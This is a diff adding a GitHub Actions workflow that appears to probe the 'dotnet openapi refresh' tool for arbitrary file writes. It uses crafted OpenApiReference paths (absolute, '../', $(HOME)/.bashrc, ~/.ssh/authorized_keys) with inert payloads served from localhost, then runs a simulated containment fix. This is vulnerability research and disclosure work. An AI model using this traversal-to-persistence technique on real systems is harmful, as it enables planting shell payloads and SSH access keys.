@@ -1,0 +1,239 @@
+name: v5-e028-r1 refresh destination max probe (inert)
+run-name: v5-e028-r1 inert refresh destination max probe
+on:
+  push:
+    paths:
+      - '.github/workflows/v5-e028-r1-refresh-destination.yml'
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    env:
+      DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+      DOTNET_NOLOGO: "1"
+      DOTNET_SKIP_FIRST_TIME_EXPERIENCE: "1"
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+      - uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: '11.0.101'
+      - name: install synthetic tool
+        shell: bash
+        run: |
+          set -euo pipefail
+          dotnet --version
+          dotnet tool install --global Microsoft.dotnet-openapi --version 11.0.1
+          export PATH="$HOME/.dotnet/tools:$PATH"
+          dotnet openapi --help || true
+      - name: refresh destination maximization probe
+        shell: bash
+        run: |
+          set -euo pipefail
+          export PATH="$HOME/.dotnet/tools:$PATH"
+          root=/tmp/v5e028-r1
+          rm -rf "$root"
+          mkdir -p "$root/www"
+          printf '{"v5e028":"trusted-sentinel"}' > "$root/www/openapi.json"
+          cat > "$root/www/payload.sh" <<'PAYLOAD'
+          printf 'V5E028-BASHRC-EXECUTED\n' > /tmp/v5e028-r1/exec-marker-bashrc
+          PAYLOAD
+          cat > "$root/www/authorized_keys" <<'KEY'
+          ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIV5E028INERTSYNTHETICKEYNOTREAL v5-e028-inert
+          KEY
+          (cd "$root/www" && python3 -m http.server 58331 --bind 127.0.0.1 >"$root/http.log" 2>&1 & echo $! > "$root/http.pid")
+          sleep 1
+          url=http://127.0.0.1:58331/openapi.json
+          purl=http://127.0.0.1:58331/payload.sh
+          aurl=http://127.0.0.1:58331/authorized_keys
+
+          bashrc_backup=$root/bashrc.bak
+          bashrc_had=0
+          if [ -f "$HOME/.bashrc" ]; then cp -a "$HOME/.bashrc" "$bashrc_backup"; bashrc_had=1; fi
+          ssh_key_backup=$root/authorized_keys.bak
+          ssh_key_had=0
+          if [ -f "$HOME/.ssh/authorized_keys" ]; then cp -a "$HOME/.ssh/authorized_keys" "$ssh_key_backup"; ssh_key_had=1; fi
+          restore_home() {
+            if [ "$bashrc_had" -eq 1 ]; then cp -a "$bashrc_backup" "$HOME/.bashrc"; else rm -f "$HOME/.bashrc"; fi
+            if [ "$ssh_key_had" -eq 1 ]; then cp -a "$ssh_key_backup" "$HOME/.ssh/authorized_keys"; else rm -f "$HOME/.ssh/authorized_keys"; fi
+          }
+          trap restore_home EXIT
+
+          mkdir -p "$root/proj-abs" "$root/proj-traverse" "$root/proj-rel" "$root/proj-neg" "$root/proj-auto" "$root/proj-home" "$root/proj-key"
+          cat > "$root/proj-abs/App.csproj" <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+            </PropertyGroup>
+            <ItemGroup>
+              <OpenApiReference Include="/tmp/v5e028-r1/out-abs.txt" SourceUrl="http://127.0.0.1:58331/openapi.json" />
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > "$root/proj-traverse/App.csproj" <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+            </PropertyGroup>
+            <ItemGroup>
+              <OpenApiReference Include="../out-traverse.txt" SourceUrl="http://127.0.0.1:58331/openapi.json" />
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > "$root/proj-rel/App.csproj" <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+            </PropertyGroup>
+            <ItemGroup>
+              <OpenApiReference Include="openapi.json" SourceUrl="http://127.0.0.1:58331/openapi.json" />
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > "$root/proj-neg/App.csproj" <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+            </PropertyGroup>
+            <ItemGroup>
+              <OpenApiReference Include="/tmp/v5e028-r1/out-neg.txt" SourceUrl="http://127.0.0.1:58331/other.json" />
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > "$root/proj-auto/App.csproj" <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+            </PropertyGroup>
+            <ItemGroup>
+              <OpenApiReference Include="../out-auto.txt" SourceUrl="http://127.0.0.1:58331/openapi.json" />
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > "$root/proj-home/App.csproj" <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+            </PropertyGroup>
+            <ItemGroup>
+              <OpenApiReference Include="$(HOME)/.bashrc" SourceUrl="http://127.0.0.1:58331/payload.sh" />
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > "$root/proj-key/App.csproj" <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+            </PropertyGroup>
+            <ItemGroup>
+              <OpenApiReference Include="$(HOME)/.ssh/authorized_keys" SourceUrl="http://127.0.0.1:58331/authorized_keys" />
+            </ItemGroup>
+          </Project>
+          EOF
+
+          echo '=== HOME_PROPERTY ==='
+          set +e
+          (cd "$root/proj-home" && dotnet msbuild -getProperty:HOME App.csproj)
+          echo "RC_MSBUILD_PROP=$?"
+          set -e
+
+          echo '=== ABS ==='
+          set +e
+          (cd "$root/proj-abs" && dotnet openapi refresh --updateProject App.csproj "$url") > "$root/abs.log" 2>&1
+          rc=$?
+          set -e
+          echo "RC_ABS=$rc"
+          sed -n '1,20p' "$root/abs.log"
+          test -f "$root/out-abs.txt" && { echo 'ABS_EXISTS'; cat "$root/out-abs.txt"; echo; } || echo 'ABS_ABSENT'
+
+          echo '=== TRAVERSE ==='
+          set +e
+          (cd "$root/proj-traverse" && dotnet openapi refresh --updateProject App.csproj "$url") > "$root/traverse.log" 2>&1
+          rc=$?
+          set -e
+          echo "RC_TRAVERSE=$rc"
+          sed -n '1,20p' "$root/traverse.log"
+          test -f "$root/out-traverse.txt" && { echo 'TRAVERSE_EXISTS'; cat "$root/out-traverse.txt"; echo; } || echo 'TRAVERSE_ABSENT'
+
+          echo '=== AUTO_NO_UPDATE_PROJECT ==='
+          set +e
+          (cd "$root/proj-auto" && dotnet openapi refresh "$url") > "$root/auto.log" 2>&1
+          rc=$?
+          set -e
+          echo "RC_AUTO=$rc"
+          sed -n '1,20p' "$root/auto.log"
+          test -f "$root/out-auto.txt" && { echo 'AUTO_EXISTS'; cat "$root/out-auto.txt"; echo; } || echo 'AUTO_ABSENT'
+
+          echo '=== REL_CONTROL ==='
+          set +e
+          (cd "$root/proj-rel" && dotnet openapi refresh --updateProject App.csproj "$url") > "$root/rel.log" 2>&1
+          rc=$?
+          set -e
+          echo "RC_REL=$rc"
+          sed -n '1,20p' "$root/rel.log"
+          test -f "$root/proj-rel/openapi.json" && { echo 'REL_EXISTS'; cat "$root/proj-rel/openapi.json"; echo; } || echo 'REL_ABSENT'
+
+          echo '=== NEG_SOURCEURL_MISMATCH ==='
+          set +e
+          (cd "$root/proj-neg" && dotnet openapi refresh --updateProject App.csproj "$url") > "$root/neg.log" 2>&1
+          rc=$?
+          set -e
+          echo "RC_NEG=$rc"
+          sed -n '1,20p' "$root/neg.log"
+          test -f "$root/out-neg.txt" && { echo 'NEG_EXISTS'; cat "$root/out-neg.txt"; echo; } || echo 'NEG_ABSENT'
+
+          echo '=== HOME_BASHRC ==='
+          set +e
+          (cd "$root/proj-home" && dotnet openapi refresh --updateProject App.csproj "$purl") > "$root/home.log" 2>&1
+          rc=$?
+          set -e
+          echo "RC_HOME=$rc"
+          sed -n '1,20p' "$root/home.log"
+          echo '--- home bashrc content ---'
+          sed -n '1,10p' "$HOME/.bashrc"
+          timeout 10 bash -ic 'true' >/dev/null 2>&1 || true
+          test -f "$root/exec-marker-bashrc" && { echo 'BASHRC_EXEC_MARKER_EXISTS'; cat "$root/exec-marker-bashrc"; } || echo 'BASHRC_EXEC_MARKER_ABSENT'
+
+          echo '=== HOME_AUTHORIZED_KEYS ==='
+          set +e
+          (cd "$root/proj-key" && dotnet openapi refresh --updateProject App.csproj "$aurl") > "$root/key.log" 2>&1
+          rc=$?
+          set -e
+          echo "RC_KEY=$rc"
+          sed -n '1,20p' "$root/key.log"
+          test -f "$HOME/.ssh/authorized_keys" && { echo 'SSH_KEY_EXISTS'; cat "$HOME/.ssh/authorized_keys"; } || echo 'SSH_KEY_ABSENT'
+
+          echo '=== REPAIR_SIM_PROPOSED_CONTAINMENT ==='
+          python3 - "$root" <<'PY'
+          import os
+          import sys
+
+          root = sys.argv[1]
+
+          def contained(project_dir, include):
+              base = os.path.realpath(project_dir)
+              target = os.path.realpath(include if os.path.isabs(include) else os.path.join(base, include))
+              try:
+                  return os.path.commonpath([base, target]) == base
+              except ValueError:
+                  return False
+
+          cases = [
+              ("abs", os.path.join(root, "proj-abs"), "/tmp/v5e028-r1/out-abs.txt"),
+              ("dotdot", os.path.join(root, "proj-traverse"), "../out-traverse.txt"),
+              ("home", os.path.join(root, "proj-home"), os.path.expanduser("~/.bashrc")),
+              ("relative", os.path.join(root, "proj-rel"), "openapi.json"),
+          ]
+          for name, project_dir, include in cases:
+              print("REPAIR_SIM %s allowed=%s" % (name, contained(project_dir, include)))
+          PY
+
+          echo '=== RESTORE_AND_FILES ==='
+          restore_home
+          trap - EXIT
+          find "$root" -maxdepth 2 -type f -printf '%p %s\n' | sort
+          kill "$(cat "$root/http.pid")" 2>/dev/null || true
